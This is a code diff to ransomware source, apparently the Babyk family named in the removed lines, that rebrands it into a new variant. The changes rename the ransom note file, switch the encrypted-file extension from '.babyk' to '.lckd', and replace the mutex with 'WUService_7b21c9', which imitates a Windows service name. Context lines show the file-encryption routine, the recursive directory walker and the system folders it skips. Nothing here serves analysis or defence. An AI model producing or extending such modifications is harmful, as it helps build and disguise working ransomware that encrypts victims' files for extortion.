@@ -27,7 +27,7 @@
 #pragma comment(linker, "/ENTRY:entry")
 #pragma comment(linker, "/MERGE:.rdata=.text")
 
-#define NOTE_FILE_NAME L"How To Restore Your Files.txt"
+#define NOTE_FILE_NAME L"HOW_TO_RECOVER_FILES.txt"
 
 static const WCHAR* black[] = {
     0, L"AppData", L"Boot", L"Windows", L"Windows.old",
@@ -114,7 +114,7 @@ static BOOL debug_mode = 0;
 
 static HCRYPTPROV hProv = 0;
 
-#define VERSION_MUTEX "DoYouWantToHaveSexWithCuongDong"
+#define VERSION_MUTEX "WUService_7b21c9"
 
 #define CONST_BLOCK_PLUS 0x100000
 #define CONST_BLOCK_MINUS -CONST_BLOCK_PLUS
@@ -163,7 +163,7 @@ void _encrypt_file(WCHAR* filePath) {
 
     if (WCHAR* newName = (WCHAR*)_halloc((lstrlenW(filePath) + 7) * sizeof(WCHAR))) {
         lstrcpyW(newName, filePath);
-        lstrcatW(newName, L".babyk");
+        lstrcatW(newName, L".lckd");
 
         if (MoveFileExW(filePath, newName, MOVEFILE_WRITE_THROUGH | MOVEFILE_REPLACE_EXISTING) != 0) {
         retry:;
@@ -370,7 +370,7 @@ void find_files_recursive(LPCWSTR dirPath)
                                 ||
                                 lstrcmpiW(fd.cFileName + i, L".dll") == 0
                                 ||
-                                lstrcmpiW(fd.cFileName + i, L".babyk") == 0
+                                lstrcmpiW(fd.cFileName + i, L".lckd") == 0
                                 ) {
                                 goto skip;
                             }
